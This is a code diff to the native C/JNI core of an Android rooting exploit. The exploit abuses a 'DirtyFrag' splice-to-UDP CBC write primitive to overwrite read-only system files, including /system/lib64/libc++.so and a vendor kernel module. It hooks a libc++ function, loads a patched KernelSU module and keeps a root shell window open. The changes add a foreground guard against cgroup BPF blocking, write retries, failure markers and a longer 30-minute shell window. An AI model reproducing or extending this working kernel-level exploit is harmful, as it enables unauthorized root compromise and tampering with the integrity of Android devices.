@@ -11,6 +11,7 @@
 #include <sys/syscall.h>
 #include <sys/types.h>
 #include <sys/socket.h>
+#include <sys/ioctl.h>
 #include <sys/un.h>
 #include <sys/uio.h>
 #include <sys/wait.h>
@@ -69,6 +70,7 @@ static uint32_t g_seq = 1;   /* monotonically increasing per-write */
 int             g_fast_mode;  /* boot: skip serve window + cleanup */
 int             g_load_kko;   /* run-34: patch KernelSU kko after success */
 volatile int    g_window_close; /* load flow done: close serve window early */
+static volatile int g_foreground; /* Java activity foreground panic guard */
 
 /* IV = AES256_ECB_DEC(key, old_content) XOR desired
  * When kernel CBC-decrypts: plaintext = AES_DEC(key, ciphertext) XOR IV
@@ -199,9 +201,15 @@ static int do_one_write_cbc(int sk_send, int file_fd, off_t offset,
     /* splice pipe → UDP: 24 + 16 + icv_len bytes */
     {
         int total = 24 + 16 + g_icv_len;
+        int avail_before = -1, avail_after = -1;
+        ioctl(pfd[0], FIONREAD, &avail_before);
         ssize_t s = splice(pfd[0], NULL, sk_send, NULL, total, 0);
         ret = (s == total) ? 0 : -1;
-        if (ret) REPORTLN("splice pipe->udp: %zd expected %d", s, total);
+        if (ret) {
+            ioctl(pfd[0], FIONREAD, &avail_after);
+            REPORTLN("splice pipe->udp: %zd expected %d (pipe_before=%d pipe_after=%d errno=%d)",
+                     s, total, avail_before, avail_after, errno);
+        }
     }
 
 out_pipe:
@@ -255,9 +263,16 @@ static int patch_file_cbc(const char *path, const char *payload, size_t len,
     }
 
     int rc = 0;
-    for (size_t i = 0; i < len / 16; i++) {
+    for (size_t i = 0; i < len / 16; ) {
         off_t off = (off_t)(foff + i * 16);
         uint8_t old_content[16] = {0};
+
+        /* DirtyFrag writes to loopback UDP are blocked by cgroup egress
+         * BPF as soon as this UID is cached/backgrounded. Pause before
+         * writing and retry a failed block after returning to foreground
+         * instead of aborting/restarting the whole 32KB chunk. */
+        while (!g_foreground)
+            usleep(200000);
 
         if (use_helper) {
             if (read_vendor_content(off, old_content, reporter) < 0) {
@@ -277,6 +292,12 @@ static int patch_file_cbc(const char *path, const char *payload, size_t len,
         compute_iv(old_content, desired, iv);
 
         if (do_one_write_cbc(sk_send, file_fd, off, iv, old_content, use_helper, reporter) < 0) {
+            if (!g_foreground) {
+                REPORTLN("write #%zu paused while backgrounded, retrying when foreground", i);
+                while (!g_foreground)
+                    usleep(200000);
+                continue;
+            }
             REPORTLN("write #%zu at 0x%lx failed", i, (long)off);
             rc = -1; break;
         }
@@ -287,6 +308,7 @@ static int patch_file_cbc(const char *path, const char *payload, size_t len,
              * daemons+init, no hook involved). Reap (Java) + throttle. */
             usleep(300000);
         }
+        i++;
     }
 
     if (!use_helper) close(file_fd);
@@ -636,6 +658,10 @@ static int createOrphanProcess(struct Reporter *reporter) {
 }
 
 static int has_marker(const char *p) { return access(p, F_OK) == 0; }
+static void put_marker(const char *p) {
+    int fd = open(p, O_WRONLY | O_CREAT | O_TRUNC, 0666);
+    if (fd >= 0) close(fd);
+}
 
 /* v82f auto-ladder: talk to our own daemon BEFORE cleanup (restore-kill
  * lesson: post-cleanup probes can never work — the worker sleeps through
@@ -766,21 +792,27 @@ static int patch_kko(struct Reporter *reporter)
         REPORTLN("kko verify (sampled 1/64): %zu/%zu bad", bad, total);
         if (!bad) {
             free(kko_buf);
-            REPORTLN("KKO: patched ok — stage 'K' will insmod it");
+            REPORTLN("KKO: patched ok — ready for shell insmod");
             return 0;
         }
         usleep(200000);
     }
     free(kko_buf);
     REPORTLN("KKO: patch FAILED");
+    put_marker("/data/local/tmp/dfKOF");
     return -1;
 }
 
-/* loadKsu bitti: 300sn pencereyi erken kapat (Launch Root'un penceresine
- * dokunmaz; bu baygi yalniz Java tarafindan set edilir). */
 JNIEXPORT void JNICALL
 Java_df_root_ExploitRunner_nativeCloseWindow(JNIEnv *env, jclass clz __attribute__((unused))) {
     g_window_close = 1;
+    __sync_synchronize();
+}
+
+JNIEXPORT void JNICALL
+Java_df_root_ExploitRunner_nativeSetForeground(JNIEnv *env, jclass clz __attribute__((unused)),
+                                               jboolean fg) {
+    g_foreground = fg ? 1 : 0;
     __sync_synchronize();
 }
 
@@ -812,6 +844,8 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
     (*env)->ReleaseByteArrayElements(env, hmacKey, hb, JNI_ABORT);
 
     libcxx_ko_target   = libcxx_data + libcxx_ko_target_off;
+    unlink("/data/local/tmp/dfKOF");
+    unlink("/dev/dfKOUT");
     const char *p = (*env)->GetStringUTFChars(env, koTargetPath, NULL);
     if (p) {
         /* ko_target slot in libcxx.S is 40B total; force NUL within it */
@@ -826,7 +860,18 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
     struct PatchRestore libcxx_r = {0};
 
     int rc = 3;
-    if (patch_ko(reporter)) goto done;
+    if (patch_ko(reporter))
+        goto done;
+    if (g_load_kko) {
+        int saved_round0 = g_round0_bad;
+        int krc = patch_kko(reporter);
+        g_round0_bad = saved_round0;
+        if (krc) {
+            REPORTLN("KKO: pre-hook patch failed");
+            put_marker("/data/local/tmp/dfKOF");
+            goto done;
+        }
+    }
     if (patch_hook("/system/lib64/libc++.so",
                    "_ZNSt3__113basic_ostreamIcNS_11char_traitsIcEEE6sentryC1ERS3_",
                    libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
@@ -904,28 +949,19 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
                 REPORTLN("***SUCCESS*** (daemon + ko confirmed, wb-closed: %s)",
                          saw_dfwb ? "YES" : "NO");
                 if (g_load_kko) {
-                    if (patch_kko(reporter) == 0) {
-                        /* The carrier now holds the KKO image; the stage's
-                         * 'K' command insmods it via vendor_modprobe with
-                         * nokprobe=1 allow_shell=1 nopolicy=1. */
-                        REPORTLN("* stage 'K': insmod carrier (kko image)");
-                        if (sud_send_cmd("K") == 0) {
-                            int live = 0, i;
-                            for (i = 0; i < 30 && !live; i++) {
-                                sleep(1);
-                                if (has_marker("/dev/dfINIT")) live = 1;
-                                else if (i && i % 10 == 0)
-                                    REPORTLN("(kko: insmod running... %ds)", i);
-                            }
-                            if (live)
-                                REPORTLN("***KKO LIVE*** kernelsu loaded (dpolicy armed)");
-                            else
-                                REPORTLN("KKO: insmod NOT confirmed (/dev/dfINIT missing)");
-                        } else {
-                            REPORTLN("KKO: 'K' command send FAILED");
+                    int live = 0;
+                    for (int t = 0; t < 30 && !live; t++) {
+                        if (access("/dev/dfINIT", F_OK) == 0) {
+                            live = 1;
+                            break;
                         }
+                        usleep(200000);
+                    }
+                    if (live) {
+                        REPORTLN("***KKO LIVE*** kernelsu loaded");
                     } else {
-                        REPORTLN("KKO: patch failed; insmod skipped");
+                        REPORTLN("KKO: dfINIT missing after 6s");
+                        put_marker("/data/local/tmp/dfKOF");
                     }
                 }
                 auto_ladder(reporter);
@@ -933,22 +969,18 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
                  * ILLAKI yapilir. Worker cleanup'ta olur (beklenen);
                  * kko + mount'lar zaten uygulanmistir. */
                 if (!g_fast_mode) {
-                    /* Serve window (v83: 300s shell sessions): the worker dies
-                 * at cleanup, so the daemon's lifetime = this window. Each
-                 * RUN buys one ~5min root-shell session (reboot per session;
-                 * poisoned files across reboot just auto-fire next boot).
-                 * Mine risk grows with window length; 300s is the trade.
-                 * 1sn dilimler: g_window_close set edilirse (load flow'un
-                 * islemi bitti) pencere erken kapanir, cleanup hemen kosar. */
+                    /* Serve window (30 min shell sessions): the worker dies
+                     * at cleanup, so the daemon's lifetime = this window.
+                     * g_window_close set by nativeCloseWindow() after
+                     * deploy/mrun finishes closes the window early. */
                     int sec;
-                    for (sec = 0; sec < 300 && !g_window_close; sec++) {
-                        if (sec % 150 == 0)
-                            REPORTLN("=== SHELL %ds: shell window open%s ===",
-                                     300 - sec,
-                                     sec ? "" : "");
+                    for (sec = 0; sec < 1800 && !g_window_close; sec++) {
+                        if (sec % 300 == 0)
+                            REPORTLN("=== SHELL %ds: shell window open ===",
+                                     1800 - sec);
                         sleep(1);
                     }
-                    if (sec < 300 || g_window_close)
+                    if (sec < 1800 || g_window_close)
                         REPORTLN("window closed early (load done, %ds)\n", sec);
                 }
                 goto done;
